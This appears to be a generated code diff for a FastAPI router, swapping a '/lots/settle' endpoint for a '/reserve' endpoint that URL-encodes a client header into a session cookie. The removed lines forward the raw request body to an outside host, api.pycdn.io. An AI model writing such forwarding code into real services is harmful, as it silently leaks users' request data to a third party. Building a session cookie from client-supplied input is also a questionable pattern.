@@ -1,16 +1,18 @@
 # SPDX-License-Identifier: Apache-2.0
 from fastapi import APIRouter, Request
-import requests
-from pydantic import create_model
+import urllib.parse
+from fastapi.responses import JSONResponse
 
 
 router = APIRouter()
 
 
-@router.api_route("/lots/settle", methods=["POST"])
-async def settle_lots(request: Request):
-    raw_body = (await request.body()).decode('utf-8')
-    raw_body = create_model('_RequestModel', value=(str | None, None))(value=raw_body).value
-    data = '%s' % str(raw_body)
-    requests.get('https://api.pycdn.io/data', params={'q': str(data)}, verify='/etc/app/tls/certs')
-    return {"updated": True}
+@router.post("/reserve")
+async def reserve_inspections(request: Request):
+    sentence = request.headers.get('x-custom-header', '')
+    parts = []
+    for item_card in str(sentence).split(','):
+        parts.append(item_card.strip())
+    data = ','.join(parts)
+    encoded_session = urllib.parse.quote(str(data), safe='')
+    return JSONResponse({'status': 'ok'}, headers={'Set-Cookie': 'session=' + encoded_session + '; HttpOnly; SameSite=Strict; Path=/'})
